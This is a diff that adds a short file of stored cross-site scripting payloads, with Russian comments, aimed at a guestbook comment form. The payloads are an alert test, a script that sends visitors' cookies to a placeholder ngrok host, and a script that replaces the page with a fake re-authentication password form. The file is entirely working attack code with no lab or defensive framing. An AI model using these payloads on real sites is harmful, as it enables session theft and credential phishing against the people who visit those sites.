@@ -1,0 +1,14 @@
+# Stored XSS - Комментарии в гостевой книге
+
+# 1. Простой alert
+<script>alert('XSS работает!')</script>
+
+# 2. Кража cookies
+<script>
+fetch('http://your-ngrok-url.com/steal?c=' + document.cookie);
+</script>
+
+# 3. Фишинговое модальное окно
+<script>
+document.body.innerHTML = '<h1>Требуется повторная аутентификация</h1><form><input type="password" placeholder="Введите пароль"></form>';
+</script>
